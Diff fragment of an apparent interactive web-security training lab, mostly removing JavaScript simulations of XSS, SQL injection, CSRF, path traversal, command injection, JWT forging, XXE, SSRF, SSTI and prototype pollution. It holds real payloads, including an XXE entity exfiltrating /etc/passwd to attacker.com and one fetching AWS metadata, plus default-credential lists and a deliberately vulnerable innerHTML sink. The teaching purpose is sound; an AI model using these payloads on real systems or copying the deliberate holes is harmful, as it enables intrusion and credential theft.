-  debug: `HTTP/1.1 200 OK\n\nphpinfo()\n\nPHP Version 8.1.12\nSystem: Linux webserver01 5.15.0 #1 SMP x86_64\nDocument Root: /var/www/html\n\n_ENV variables:\nDB_HOST=db.internal.corp:3306\nDB_USER=webapp\nDB_PASS=Sup3rS3cr3t!2024\nSECRET_KEY=a9f2e8c1d4b7\nAWS_SECRET_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY`,
-  headers: `HTTP/1.1 200 OK\nServer: Apache/2.4.52 (Ubuntu)\nX-Powered-By: PHP/8.1.12\nX-AspNet-Version: 4.0.30319\nX-Generator: WordPress 6.3.1\nX-Debug-Token: 3f9a2b\nVia: 1.1 internal-proxy-01.corp.com\n\n[Attacker learns: OS, versions, proxy topology]`,
-  source: `HTTP/1.1 200 OK\n\n[core]\n\trepositoryformatversion = 0\n\tfilemode = true\nbare = false\n[remote "origin"]\n\turl = https://github.com/corp/internal-webapp\n\tfetch = +refs/heads/*:refs/remotes/origin/*\n\n⚡ .git exposed! Attacker can dump entire source code:\ngit-dumper https://target.com/.git ./output`,
-  env: `HTTP/1.1 200 OK\n\nDB_CONNECTION=mysql\nDB_HOST=db.prod.internal\nDB_PORT=3306\nDB_DATABASE=production\nDB_USERNAME=root\nDB_PASSWORD=Pr0duct10n@2024!\n\nAWS_KEY=AKIAIOSFODNN7EXAMPLE\nAWS_SECRET=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\nSTRIPE_SECRET=sk_live_51H...\n\n⚡ FULL CREDENTIAL DUMP VIA .env EXPOSURE`,
-  sitemap: `HTTP/1.1 200 OK\n\n<?xml version="1.0"?>\n<urlset>\n  <url><loc>https://corp.com/admin/</loc></url>\n  <url><loc>https://corp.com/admin/users</loc></url>\n  <url><loc>https://corp.com/api/v1/internal/metrics</loc></url>\n  <url><loc>https://corp.com/api/v1/debug/dump</loc></url>\n  <url><loc>https://corp.com/backup/db_2024.sql.gz</loc></url>\n</urlset>\n\n[Admin paths and backup files discovered!]`
-};
-
-function infoDisclose(type) {
-  const out = document.getElementById('info-out');
-  const color = type === 'sitemap' ? 'var(--warn)' : 'var(--red)';
-  out.innerHTML = `<span style="color:${color}">${escapeHTML(infoResponses[type])}</span>`;
-}
-
-// ─── Default Creds ─────────────────────────────────────────────────────────
-const defaultCreds = {
-  router:     [['admin','admin'],['admin','password'],['admin',''],['root','']],
-  phpmyadmin: [['root',''],['root','root'],['admin','admin']],
-  jenkins:    [['admin','admin'],['jenkins','jenkins']],
-  grafana:    [['admin','admin']],
-  tomcat:     [['tomcat','tomcat'],['admin','admin'],['tomcat','s3cret']],
-  mongo:      [['',''],['admin','']],
-};
-
-function fillCreds(u, p) {
-  document.getElementById('cred-user').value = u;
-  document.getElementById('cred-pass').value = p;
-}
-
-function tryDefaultCreds() {
-  const target = document.getElementById('cred-target').value;
-  const user = document.getElementById('cred-user').value;
-  const pass = document.getElementById('cred-pass').value;
-  const out = document.getElementById('cred-out');
-
-  const valid = defaultCreds[target] || [];
-  const match = valid.find(([u,p]) => u === user && p === pass);
-
-  out.innerHTML = `<span class="prompt">Attempting login to ${target}...\n</span>`;
-  out.innerHTML += `<span class="muted-t">POST /login HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\nusername=${escapeHTML(user)}&password=${escapeHTML(pass||'(empty)')}\n</span>`;
-
-  setTimeout(() => {
-    if (match) {
-      appendTerm('cred-out', `<span class="error-t">HTTP/1.1 200 OK\n\n✓ LOGIN SUCCESSFUL with DEFAULT CREDENTIALS!\nusername: ${user} / password: ${pass||'(empty)'}\n\nFull admin access granted.\nTarget: ${target.toUpperCase()}\nAttacker has complete control of service!</span>`);
-    } else {
-      appendTerm('cred-out', `<span class="success">HTTP/1.1 401 Unauthorized\n\n✗ Invalid credentials — not a match for this service.\nTry: ${valid.map(([u,p])=>u+':'+(p||'(empty)')).join(', ')}</span>`);
-    }
-  }, 600);
-}
-
-// ─── Stored XSS ────────────────────────────────────────────────────────────
-let storedComments = [];
-function storedXSS() {
-  const name = document.getElementById('stored-name').value;
-  const comment = document.getElementById('stored-comment').value;
-  storedComments.push({ name, comment });
-
-  const container = document.getElementById('stored-comments');
-  container.innerHTML = '';
-  storedComments.forEach(c => {
-    const div = document.createElement('div');
-    div.style.cssText = 'border-bottom:1px solid var(--border);padding:8px 0;margin-bottom:6px';
-    const nameEl = document.createElement('strong');
-    nameEl.style.color = 'var(--cyan)';
-    nameEl.textContent = c.name + ': ';
-    div.appendChild(nameEl);
-    const commentEl = document.createElement('span');
-    // Vulnerable: innerHTML
-    commentEl.innerHTML = c.comment; // INTENTIONALLY VULNERABLE
-    div.appendChild(commentEl);
-    container.appendChild(div);
+  };
+  updateDoneBtn();
+  document.getElementById('done-btn').addEventListener('click', () => {
+    completed.add(key);
+    updateDoneBtn();
+    document.getElementById('prog-num').textContent = completed.size + ' / 18';
+    document.getElementById('prog-fill').style.width = (completed.size/18*100)+'%';
   });
 
-  // Detect payloads
-  if (comment.includes('<script') || comment.includes('onerror') || comment.includes('onload') || comment.includes('fetch') || comment.includes('btoa')) {
-    setTimeout(() => {
-      const note = document.createElement('div');
-      note.style.cssText = 'background:#200010;border:1px solid var(--red);padding:8px 12px;border-radius:3px;margin-top:8px;font-size:11px;color:var(--red)';
-      note.textContent = '⚡ XSS payload stored! Now fires for EVERY user who views this page. Simulated: cookie exfiltration, session hijack, or keylogger installed.';
-      container.after(note);
-    }, 200);
-  }
+  // Description card
+  const descCard = document.createElement('div');
+  descCard.className = 'card';
+  descCard.innerHTML = `<div class="chd"><div class="dot" style="background:var(--cyan)"></div>DESCRIPTION</div><div class="cbd"><div class="desc">${v.desc}</div></div>`;
+  main.appendChild(descCard);
+
+  // Lab card
+  const labCard = document.createElement('div');
+  labCard.className = 'card';
+  labCard.innerHTML = `<div class="chd"><div class="dot" style="background:var(--red)"></div>INTERACTIVE EXPLOIT LAB</div><div class="cbd" id="lab-body"></div>`;
+  main.appendChild(labCard);
+  v.render(document.getElementById('lab-body'));
+
+  // Solution card
+  const solCard = document.createElement('div');
+  solCard.className = 'card';
+  let solVisible = false;
+  const solId = 'sol-'+key+'-'+Date.now();
+  solCard.innerHTML = `
+    <div class="chd" id="sol-toggle" style="cursor:pointer">
+      <div class="dot" style="background:var(--green)"></div>
+      SOLUTION / REMEDIATION
+      <span class="sol-toggle" id="sol-arrow">▶ CLICK TO REVEAL</span>
+    </div>
+    <div class="cbd">
+      <div class="sol" id="${solId}">${H(v.sol)}</div>
+      <div id="sol-hint" style="font-family:var(--ui);font-size:12px;color:var(--muted)">⚠ Try exploiting the lab before viewing the solution.</div>
+    </div>
+  `;
+  main.appendChild(solCard);
+  document.getElementById('sol-toggle').addEventListener('click', () => {
+    solVisible = !solVisible;
+    const el = document.getElementById(solId);
+    const hint = document.getElementById('sol-hint');
+    const arrow = document.getElementById('sol-arrow');
+    el.classList.toggle('show', solVisible);
+    hint.style.display = solVisible ? 'none' : 'block';
+    arrow.textContent = solVisible ? '▼ COLLAPSE' : '▶ CLICK TO REVEAL';
+  });
+
+  main.scrollTop = 0;
 }
-
-// ─── DOM XSS ───────────────────────────────────────────────────────────────
-function domXSS() {
-  const val = document.getElementById('dom-hash').value;
-  const sink = document.getElementById('dom-sink').value;
-  const out = document.getElementById('dom-output');
-  const log = document.getElementById('dom-log');
-
-  log.innerHTML = `<span class="prompt">URL: https://app.com/#${escapeHTML(val)}\nSink: ${sink}\n</span>`;
-
-  if (sink === 'textContent') {
-    out.textContent = val;
-    appendTerm('dom-log', `<span class="success">✓ textContent used — safe! HTML special chars not interpreted.</span>`);
-    return;
-  }
-
-  const isPayload = /<|javascript:|on\w+=/i.test(val);
-  if (isPayload) {
-    out.style.borderColor = 'var(--red)';
-    out.innerHTML = `<span style="color:var(--red)">⚡ PAYLOAD INJECTED VIA ${sink}!\n[In real browser: payload would execute]\nInput: ${escapeHTML(val)}</span>`;
-    appendTerm('dom-log', `<span class="error-t">XSS via ${sink}! Server never saw payload.\nWAF bypassed — 100% client-side.\n\nPayload: ${escapeHTML(val)}</span>`);
-  } else {
-    out.style.borderColor = 'var(--border)';
-    out.innerHTML = val + ' <span style="color:var(--muted)">(rendered)</span>';
-    appendTerm('dom-log', `<span class="success">No XSS detected in input.</span>`);
-  }
-}
-
-// ─── SQL Injection ─────────────────────────────────────────────────────────
-const sqlDB = [
-  { id:1, username:'admin', password:'5f4dcc3b5aa765d61d8327deb882cf99', role:'admin', email:'admin@corp.com' },
-  { id:2, username:'alice', password:'7c6a180b36896a0a8c02787eeafb0e4c', role:'user', email:'alice@corp.com' },
-  { id:3, username:'bob',   password:'6cb75f652a9b52798eb6cf2201057c73', role:'user', email:'bob@corp.com' },
-];
-
-function sqlFill(u, p) {
-  document.getElementById('sqli-user').value = u;
-  document.getElementById('sqli-pass').value = p;
-}
-
-function sqliExploit() {
-  const user = document.getElementById('sqli-user').value;
-  const pass = document.getElementById('sqli-pass').value;
-  const out = document.getElementById('sqli-out');
-
-  const query = `SELECT * FROM users WHERE username='${user}' AND password='${pass}'`;
-  out.innerHTML = `<span class="prompt">Executing query:</span>\n<span class="warn-t">${escapeHTML(query)}</span>\n\n`;
-
-  const isInjected = user.includes("'") || pass.includes("'") || user.includes('--') || user.includes('/*') || user.includes('UNION') || user.includes('DROP') || user.includes('SLEEP') || user.includes('OR');
-
-  setTimeout(() => {
-    if (user.includes('DROP TABLE')) {
-      appendTerm('sqli-out', `<span class="error-t">⚡ CRITICAL: DROP TABLE executed!\nDatabase tables destroyed!\n\nError: Table 'users' doesn't exist anymore.\nData permanently lost!</span>`);
-    } else if (user.includes('UNION SELECT')) {
-      appendTerm('sqli-out', `<span class="error-t">⚡ UNION SELECT — DATA DUMP:\n${JSON.stringify(sqlDB, null, 2)}\n\nAll ${sqlDB.length} user records exposed including password hashes!</span>`);
-    } else if (user.includes('SLEEP')) {
-      appendTerm('sqli-out', `<span class="warn-t">⏱ Blind SQL Injection — SLEEP(5) detected\nQuery delayed 5 seconds → Boolean inference confirmed.\nDatabase: MySQL, confirmed via time-based blind injection.</span>`);
-    } else if (isInjected) {
-      appendTerm('sqli-out', `<span class="error-t">⚡ AUTHENTICATION BYPASSED!\nNo valid credentials required.\n\nLogged in as: ${sqlDB[0].username} (${sqlDB[0].role})\nSQLi payload broke out of string context!\nSession token: session_admin_${Math.random().toString(36).substr(2,8)}</span>`);
-    } else {
-      const found = sqlDB.find(u => u.username === user);
-      if (found) {
-        appendTerm('sqli-out', `<span class="success">HTTP/1.1 200 OK\nLogin successful: ${found.username}\nRole: ${found.role}</span>`);
-      } else {
-        appendTerm('sqli-out', `<span class="muted-t">HTTP/1.1 401 Unauthorized\nInvalid credentials.</span>`);
-      }
-    }
-  }, 400);
-}
-
-// ─── CSRF ──────────────────────────────────────────────────────────────────
-let balance = 10000;
-function csrfAttack(defended) {
-  const out = document.getElementById('csrf-out');
-  const balEl = document.getElementById('csrf-balance');
-  const csrfToken = document.getElementById('csrf-session').textContent;
-
-  out.innerHTML = `<span class="prompt">Victim loads attacker.com in their browser...\n</span>`;
-  out.innerHTML += `<span class="muted-t">[Browser auto-submits hidden form to bank.com]\n\n</span>`;
-
-  setTimeout(() => {
-    if (defended) {
-      appendTerm('csrf-out', `POST /transfer HTTP/1.1\nHost: bank.com\nCookie: session=${csrfToken}\nContent-Type: application/x-www-form-urlencoded\n\nto=attacker&amount=5000&csrf_token=(missing)`);
-      setTimeout(() => {
-        appendTerm('csrf-out', `\n<span class="success">HTTP/1.1 403 Forbidden\n{"error": "CSRF token mismatch — request blocked!"}\n\n✓ CSRF protection worked!\nBalance unchanged: $${balance.toLocaleString()}</span>`);
-      }, 400);
-    } else {
-      appendTerm('csrf-out', `POST /transfer HTTP/1.1\nHost: bank.com\nCookie: session=${csrfToken}\nContent-Type: application/x-www-form-urlencoded\n\nto=attacker_account&amount=5000`);
-      setTimeout(() => {
-        balance -= 5000;
-        balEl.textContent = '$' + balance.toLocaleString() + '.00';
-        balEl.style.color = 'var(--red)';
-        appendTerm('csrf-out', `\n<span class="error-t">HTTP/1.1 200 OK\n{"status": "Transfer complete", "amount": "$5000"}\n\n⚡ CSRF ATTACK SUCCESSFUL!\n$5,000 transferred to attacker_account\nVictim balance: $${balance.toLocaleString()}\nVictim has no idea this happened!</span>`);
-      }, 400);
-    }
-  }, 600);
-}
-
-// ─── Clickjacking ──────────────────────────────────────────────────────────
-function toggleOverlay(show) {
-  document.getElementById('cj-overlay').style.opacity = show ? '0.75' : '0';
-}
-
-function cjClick(e) {
-  const out = document.getElementById('cj-out');
-  const overlay = document.getElementById('cj-overlay');
-  const showing = overlay.style.opacity > '0.1';
-  out.innerHTML = `<span class="prompt">User clicked at (${e.offsetX}, ${e.offsetY})</span>\n\n`;
-  setTimeout(() => {
-    if (showing) {
-      appendTerm('cj-out', `<span class="warn-t">// With overlay visible, user saw "DELETE ACCOUNT"\n// and would not click</span>`);
-    } else {
-      appendTerm('cj-out', `<span class="error-t">User thought they clicked "CLAIM NOW"\nbut actually clicked the invisible iframe button:\n\n⚡ DELETE ACCOUNT BUTTON TRIGGERED!\nAccount deletion request sent to server.\nVictim never saw the real button.</span>`);
-    }
-  }, 200);
-}
-
-// ─── Path Traversal ────────────────────────────────────────────────────────
-const fakeFSContent = {
-  'etc/passwd':   `root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nwebapp:x:1000:1000::/home/webapp:/bin/bash`,
-  'etc/shadow':   `root:$6$rounds=656000$salt$hash...:19000:0:99999:7:::\nwebapp:$6$rounds=656000$anothersalt$anotherhash...:19001:0:99999:7:::`,
-  'proc/self/environ': `PATH=/usr/local/sbin\nDB_HOST=db.internal\nDB_PASS=Pr0d_S3cr3t!\nSECRET_KEY=super_secret_jwt_key\nPWD=/var/www/html`,
-  'var/log/apache2/access.log': `192.168.1.1 - - [01/Jan/2024:12:00:00] "GET / HTTP/1.1" 200 1234\n192.168.1.2 - - [01/Jan/2024:12:01:00] "GET /?cmd=id HTTP/1.1" 200 48\n\n[Log poisoning: inject PHP via User-Agent, then include log]`,
-};
-
-function pathTraversal() {
-  let path = document.getElementById('pt-input').value;
-  const out = document.getElementById('pt-out');
-
-  out.innerHTML = `<span class="prompt">GET /download?file=${escapeHTML(path)} HTTP/1.1\n\n</span>`;
-
-  // Normalize traversal attempts
-  const normalized = path.replace(/\.\.\//g,'../').replace(/\.\.%2[fF]/g,'../').replace(/\.\.\\+/g,'../').replace(/\.{4}\//g,'../').replace(/\//g,'/');
-  const stripped = normalized.replace(/^(\.\.\/)+/,'');
-
-  setTimeout(() => {
-    // PHP wrapper
-    if (path.includes('php://')) {
-      appendTerm('pt-out', `<span class="error-t">PHP Stream Wrapper detected!\nBase64-encoded source code:\nPD9waHAgc2Vzc2lvbl9zdGFydCgpOwokaWQgPSAkX0dFVFsnaWQnXTs...\n\n⚡ SOURCE CODE DISCLOSED via php://filter wrapper!</span>`);
-      return;
-    }
-    const content = fakeFSContent[stripped];
-    if (content && path.includes('..')) {
-      appendTerm('pt-out', `<span class="error-t">HTTP/1.1 200 OK\n\n⚡ PATH TRAVERSAL SUCCESSFUL!\nFile: /${stripped}\n\n${content}</span>`);
-    } else if (path.includes('..')) {
-      appendTerm('pt-out', `<span class="warn-t">HTTP/1.1 200 OK (file not in simulation)\n⚡ Traversal sequences detected in path: ${escapeHTML(path)}\nIn real server — would attempt to read outside webroot!</span>`);
-    } else {
-      appendTerm('pt-out', `<span class="success">HTTP/1.1 200 OK\nFile: /var/www/uploads/${escapeHTML(path)}\n[File contents — normal request]</span>`);
-    }
-  }, 300);
-}
-
-// ─── Command Injection ─────────────────────────────────────────────────────
-function cmdInject() {
-  const input = document.getElementById('cmd-input').value;
-  const out = document.getElementById('cmd-out');
-  const baseCmd = `ping -c 1 `;
-
-  out.innerHTML = `<span class="prompt">$ ${escapeHTML(baseCmd + input)}\n</span>`;
-
-  const shellOps = [';','|','&&','||','`','$(','%0a','\n'];
-  const hasOp = shellOps.some(op => input.includes(op));
-
-  setTimeout(() => {
-    if (hasOp) {
-      let secondary = '';
-      if (input.includes('id') || input.includes('whoami')) secondary = 'uid=33(www-data) gid=33(www-data) groups=33(www-data)';
-      else if (input.includes('passwd')) secondary = 'root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin';
-      else if (input.includes('wget') || input.includes('curl')) secondary = 'Connecting to attacker.com...\nDownloading shell.sh...\nExecuting reverse shell!\nListening on attacker.com:4444...';
-      else if (input.includes('env') || input.includes('environ')) secondary = 'DB_PASS=Pr0d_S3cr3t!\nSECRET_KEY=jwt_secret_2024\nAWS_SECRET_KEY=wJalrXUtnFEM...';
-      else secondary = 'Command executed.';
-
-      appendTerm('cmd-out', `<span class="muted-t">PING 8.8.8.8: 56 data bytes\n64 bytes from 8.8.8.8: icmp_seq=0 time=14.2 ms\n</span>`);
-      appendTerm('cmd-out', `<span class="error-t">⚡ COMMAND INJECTION!\nShell metacharacter detected — secondary command executed:\n\n${escapeHTML(secondary)}\n\nServer OS: Linux webserver01 5.15.0\nAn attacker now has a shell!</span>`);
-    } else {
-      appendTerm('cmd-out', `<span class="success">PING ${escapeHTML(input)}: 56 data bytes\n64 bytes from ${escapeHTML(input)}: icmp_seq=0 time=22.1 ms\n\nping statistics ---\n1 packets transmitted, 1 received</span>`);
-    }
-  }, 500);
-}
-
-// ─── JWT ───────────────────────────────────────────────────────────────────
-function b64d(s) { try { return atob(s.replace(/-/g,'+').replace(/_/g,'/')); } catch(e) { return s; } }
-function b64e(s) { return btoa(s).replace(/\+/g,'-').replace(/\//g,'_').replace(/=/g,''); }
-
-function jwtAttack(type) {
-  const token = document.getElementById('jwt-input').value.trim();
-  const parts = token.split('.');
-  const out = document.getElementById('jwt-out');
-
-  if (type === 'decode') {
-    try {
-      const header = JSON.parse(b64d(parts[0]));
-      const payload = JSON.parse(b64d(parts[1]));
-      out.innerHTML = `<span class="prompt">Decoding JWT...\n\n</span>`;
-      out.innerHTML += `<span class="info-t">HEADER:\n${JSON.stringify(header,null,2)}\n\nPAYLOAD:\n${JSON.stringify(payload,null,2)}\n\nSIGNATURE:\n${parts[2]}\n\n</span>`;
-      appendTerm('jwt-out', `<span class="warn-t">⚠ JWT is NOT encrypted — payload visible to anyone!\nOnly signature provides integrity.</span>`);
-    } catch(e) { out.innerHTML = `<span class="error-t">Invalid JWT format</span>`; }
-    return;
-  }
-
-  if (type === 'none') {
-    try {
-      const payload = JSON.parse(b64d(parts[1]));
-      payload.role = 'admin';
-      payload.userId = 1;
-      const newHeader = b64e(JSON.stringify({alg:'none',typ:'JWT'}));
-      const newPayload = b64e(JSON.stringify(payload));
-      const forged = `${newHeader}.${newPayload}.`;
-      document.getElementById('jwt-input').value = forged;
-      out.innerHTML = `<span class="error-t">⚡ ALG:NONE ATTACK!\n\nForged JWT (no signature):\n${forged}\n\nPayload modified:\n${JSON.stringify(payload,null,2)}\n\nVulnerable servers accept alg:none — no signature check!\nCVE-2018-1000531 pattern</span>`;
-    } catch(e) { out.innerHTML = `<span class="error-t">Parse error</span>`; }
-    return;
-  }
-
-  if (type === 'modify') {
-    try {
-      const payload = JSON.parse(b64d(parts[1]));
-      const orig = { ...payload };
-      payload.role = 'admin';
-      payload.userId = 1;
-      payload.email = 'admin@corp.com';
-      const forgedPayload = b64e(JSON.stringify(payload));
-      out.innerHTML = `<span class="warn-t">PAYLOAD TAMPERED:\n\nOriginal: ${JSON.stringify(orig)}\nModified: ${JSON.stringify(payload)}\n\nForged token: ${parts[0]}.${forgedPayload}.INVALID_SIG\n\n⚠ Signature is now invalid — server with proper verification will reject.\nBut servers using weak/no secret are vulnerable!</span>`;
-    } catch(e) { out.innerHTML = `<span class="error-t">Parse error</span>`; }
-    return;
-  }
-
-  if (type === 'bruteforce') {
-    out.innerHTML = `<span class="prompt">Brute-forcing JWT secret with hashcat/wordlist...\n\n</span>`;
-    const wordlist = ['secret','password','jwt_secret','1234','mysecret','change_me','your-256-bit-secret'];
-    let i = 0;
-    const iv = setInterval(() => {
-      if (i < wordlist.length) {
-        appendTerm('jwt-out', `<span class="muted-t">Trying: ${wordlist[i]}</span>`);
-        i++;
-      } else {
-        clearInterval(iv);
-        appendTerm('jwt-out', `<span class="error-t">\n⚡ SECRET FOUND: "secret"\n\nNow attacker can sign arbitrary tokens:\njwt.sign({userId:1,role:'admin'}, 'secret')\n\nProtection: use crypto.randomBytes(64) as secret!</span>`);
-      }
-    }, 150);
-  }
-}
-
-// ─── XXE ───────────────────────────────────────────────────────────────────
-const xxePresets = {
-  passwd: `<?xml version="1.0"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM "file:///etc/passwd">\n]>\n<user><name>&xxe;</name></user>`,
-  ssrf:   `<?xml version="1.0"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/">\n]>\n<user><name>&xxe;</name></user>`,
-  billion:`<?xml version="1.0"?>\n<!DOCTYPE bomb [\n  <!ENTITY a "AAAA...">\n  <!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">\n  <!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">\n  <!-- Exponential expansion → OOM crash -->\n]>\n<root>&c;</root>`,
-  blind:  `<?xml version="1.0"?>\n<!DOCTYPE foo [\n  <!ENTITY % file SYSTEM "file:///etc/passwd">\n  <!ENTITY % exfil "<!ENTITY send SYSTEM 'http://attacker.com/?data=%file;'>">\n  %exfil;\n]>\n<user><name>&send;</name></user>`,
-};
-
-function xxePreset(type) { document.getElementById('xxe-input').value = xxePresets[type]; }
-
-function xxeExploit() {
-  const payload = document.getElementById('xxe-input').value;
-  const out = document.getElementById('xxe-out');
-  out.innerHTML = `<span class="prompt">POST /api/parse HTTP/1.1\nContent-Type: application/xml\n\n${escapeHTML(payload.substring(0,100))}...\n\n</span>`;
-
-  setTimeout(() => {
-    if (payload.includes('etc/passwd')) {
-      appendTerm('xxe-out', `<span class="error-t">HTTP/1.1 200 OK\n\n<?xml version="1.0"?><user><name>\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\n</name></user>\n\n⚡ XXE — /etc/passwd EXFILTRATED!</span>`);
-    } else if (payload.includes('meta-data')) {
-      appendTerm('xxe-out', `<span class="error-t">HTTP/1.1 200 OK\n\nSSRF via XXE — Metadata response:\n{"Code":"Success","Type":"AWS-HMAC","AccessKeyId":"ASIA...","SecretAccessKey":"wJalrX..."}\n\n⚡ AWS CREDENTIALS STOLEN via XXE+SSRF chain!</span>`);
-    } else if (payload.includes('bomb')) {
-      appendTerm('xxe-out', `<span class="warn-t">⚠ BILLION LAUGHS ATTACK\nXML entity expansion: 10^9 characters\nServer memory exhausted → DoS!\nProcess OOM killed.</span>`);
-    } else if (payload.includes('exfil') || payload.includes('oob')) {
-      appendTerm('xxe-out', `<span class="warn-t">OUT-OF-BAND XXE\nDNS/HTTP request to attacker.com detected.\nData exfiltrated: (base64 encoded file contents)\n\n⚡ Blind XXE — no response visible but data sent OOB!</span>`);
-    } else {
-      appendTerm('xxe-out', `<span class="success">HTTP/1.1 200 OK\n<parsed>No entity expansion detected</parsed></span>`);
-    }
-  }, 400);
-}
-
-// ─── SSRF ──────────────────────────────────────────────────────────────────
-const ssrfResponses = {
-  '169.254.169.254': `ami-id\nami-launch-index\nhostname\niam\ninstance-id\nlocal-ipv4\npublic-ipv4\n\n⚡ AWS EC2 Metadata exposed!`,
-  'iam/security-credentials': `{"Code":"Success","Type":"AWS-HMAC","AccessKeyId":"ASIAIOSFODNN7EXAMPLE","SecretAccessKey":"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY","Token":"AQoEXAMPLEH4aoAH0gNCAPy...","Expiration":"2024-01-01T12:00:00Z"}\n\n⚡ IAM CREDENTIALS STOLEN!`,
-  'localhost': `HTTP/1.1 200 OK\n{"status":"ok","version":"Jenkins 2.387.3","users":["admin"],"jobs":["deploy-production","backup"]}\n\n⚡ Internal admin panel accessed!`,
-  '10.0.0': `HTTP/1.1 200 OK\n{"secrets":["db_password":"Pr0d_S3cr3t!","api_key":"sk-prod-abc123"]}\n\n⚡ Internal API secrets exposed!`,
-  'file': `root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:...\n\n⚡ Local file read via SSRF + file:// scheme!`,
-  'dict': `+OK\nredis_version:7.0.0\nconnected_clients:3\ndb0:keys=4242,expires=0\n\n⚡ Redis accessed via SSRF + dict:// protocol!`,
-  '::1': `SSH-2.0-OpenSSH_8.9p1\n\n⚡ Internal SSH service discovered via IPv6 loopback!`,
-};
-
-function ssrfExploit() {
-  const url = document.getElementById('ssrf-input').value;
-  const out = document.getElementById('ssrf-out');
-  out.innerHTML = `<span class="prompt">POST /api/fetch HTTP/1.1\n\nurl=${escapeHTML(url)}\n\n[Server fetching URL on your behalf...]\n</span>`;
-
-  setTimeout(() => {
-    const key = Object.keys(ssrfResponses).find(k => url.includes(k));
-    if (key) {
-      appendTerm('ssrf-out', `<span class="error-t">HTTP/1.1 200 OK (server-side fetch result)\n\n${ssrfResponses[key]}</span>`);
-    } else if (url.startsWith('http://') || url.startsWith('https://')) {
-      appendTerm('ssrf-out', `<span class="success">HTTP/1.1 200 OK\nFetched external URL — response body returned.\n(External URLs allowed — consider blocklist of private ranges)</span>`);
-    } else {
-      appendTerm('ssrf-out', `<span class="warn-t">Non-HTTP scheme or unknown URL.\nCheck blocklist implementation.</span>`);
-    }
-  }, 500);
-}
-
-// ─── SSTI ──────────────────────────────────────────────────────────────────
-function sstiExploit() {
-  const input = document.getElementById('ssti-input').value;
-  const engine = document.getElementById('ssti-engine').value;
-  const out = document.getElementById('ssti-out');
-
-  out.innerHTML = `<span class="prompt">Template engine: ${engine}\nInput: ${escapeHTML(input)}\n\n</span>`;
-
-  // Detection patterns
-  const jinja = /\{\{[\s\S]*\}\}/.test(input);
-  const freemarker = /\$\{[\s\S]*\}/.test(input);
-  const math = input.match(/\{\{(\d+)\*(\d+)\}\}/);
-
-  setTimeout(() => {
-    if (math) {
-      const result = parseInt(math[1]) * parseInt(math[2]);
-      appendTerm('ssti-out', `<span class="error-t">⚡ SSTI CONFIRMED!\nTemplate evaluated: ${math[0]} = ${result}\n\nIf {{7*7}} returns 49 → vulnerable!\nEngine: ${engine}\nNext step: escalate to RCE using object traversal</span>`);
-    } else if (input.includes('__globals__') || input.includes('popen') || input.includes('subprocess')) {
-      appendTerm('ssti-out', `<span class="error-t">⚡ RCE via SSTI!\nOS command executed server-side:\n\nuid=33(www-data) gid=33(www-data)\n/etc/passwd: root:x:0:0:...\n\nFull remote code execution achieved via template injection!</span>`);
-    } else if (input.includes('config') || input.includes('settings')) {
-      appendTerm('ssti-out', `<span class="error-t">⚡ Configuration dump via SSTI:\n{"SECRET_KEY":"super_secret_2024","DATABASE_URL":"postgresql://user:pass@db/prod","DEBUG":false}\n\nApp secrets exposed!</span>`);
-    } else if (jinja || freemarker) {
-      appendTerm('ssti-out', `<span class="warn-t">Template expression detected.\nPayload: ${escapeHTML(input)}\nEngine may evaluate this — try {{7*7}} to confirm SSTI</span>`);
-    } else {
-      appendTerm('ssti-out', `<span class="success">Hello, ${escapeHTML(input)}\n\n(No template expression detected in input)</span>`);
-    }
-  }, 400);
-}
-
-// ─── Prototype Pollution ───────────────────────────────────────────────────
-function ppPreset(type) {
-  const presets = {
-    admin:       '{"__proto__": {"isAdmin": true}}',
-    qs:          '?__proto__[isAdmin]=true&__proto__[role]=admin',
-    constructor: '{"constructor": {"prototype": {"isAdmin": true}}}',
-    rce:         '{"__proto__": {"shell": "node","NODE_OPTIONS":"--inspect=0.0.0.0"}}'
-  };
-  if (presets[type]) document.getElementById('pp-input').value = presets[type];
-}
-
-function protoPollution() {
-  const input = document.getElementById('pp-input').value;
-  const scenario = document.getElementById('pp-scenario').value;
-  const out = document.getElementById('pp-out');
-  out.innerHTML = `<span class="prompt">Processing user input...\n\n</span>`;
-
-  setTimeout(() => {
-    if (input.includes('__proto__') || input.includes('constructor')) {
-      appendTerm('pp-out', `<span class="warn-t">Prototype pollution payload detected: ${escapeHTML(input)}\n\nSimulating merge into target object...\n</span>`);
-      setTimeout(() => {
-        if (scenario === 'bypass') {
-          appendTerm('pp-out', `<span class="error-t">⚡ PROTOTYPE POLLUTED!\nObject.prototype.isAdmin = true\n\nNow every object has isAdmin=true:\nconst user = {};\nconsole.log(user.isAdmin); // true ← POLLUTED!\n\nif (user.isAdmin) grantAdminAccess(); // BYPASSED!\n\nAttacker gains admin rights without credentials!</span>`);
-        } else if (scenario === 'rce') {
-          appendTerm('pp-out', `<span class="error-t">⚡ RCE via Prototype Pollution!\nObject.prototype.shell = "node"\nObject.prototype.NODE_OPTIONS = "--inspect=0.0.0.0"\n\nWhen child_process.spawn() is called:\n→ Options inherit polluted properties\n→ Node.js debugger opens on 0.0.0.0:9229\n→ Remote code execution via CDP protocol!</span>`);
-        } else {
-          appendTerm('pp-out', `<span class="error-t">⚡ Prototype pollution successful!\nAll objects in runtime affected.\nSecurity checks bypassed!</span>`);
-        }
-      }, 500);
-    } else {
-      appendTerm('pp-out', `<span class="success">Input processed safely.\nNo prototype pollution patterns detected.\nKeys validated: ${escapeHTML(input.substring(0,50))}</span>`);
-    }
-  }, 300);
-}
-
-// ─── Deserialization ───────────────────────────────────────────────────────
